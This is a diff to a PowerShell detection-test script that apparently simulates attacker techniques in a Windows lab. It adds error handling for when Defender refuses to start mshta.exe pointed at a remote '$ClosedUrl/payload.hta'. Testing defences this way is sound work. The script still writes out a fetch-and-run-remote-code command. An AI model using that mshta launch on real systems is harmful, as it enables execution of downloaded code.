@@ -61,8 +61,16 @@ function Invoke-Attempt {
     Write-Host "  ${Rule}: $FilePath $($Arguments -join ' ') ($outcome)"
 }
 
+# Defender refuses mshta's start too since signatures 1.465.17.0 (Windows 11 lab, 2026-12-09):
+# Start-Process then throws "Access is denied", which ended the scenario before regsvr32.
 function Invoke-Mshta {
-    $mshta = Start-Process -FilePath mshta.exe -ArgumentList "$ClosedUrl/payload.hta" -PassThru
+    try {
+        $mshta = Start-Process -FilePath mshta.exe -ArgumentList "$ClosedUrl/payload.hta" -PassThru
+    }
+    catch [System.InvalidOperationException] {
+        Write-Host "  mshta_remote_payload: mshta.exe $ClosedUrl/payload.hta (start refused)"
+        return
+    }
     if (-not $mshta.WaitForExit($MshtaSeconds * 1000)) { Stop-Process -Id $mshta.Id -Force }
     Write-Host "  mshta_remote_payload: mshta.exe $ClosedUrl/payload.hta (stopped)"
 }
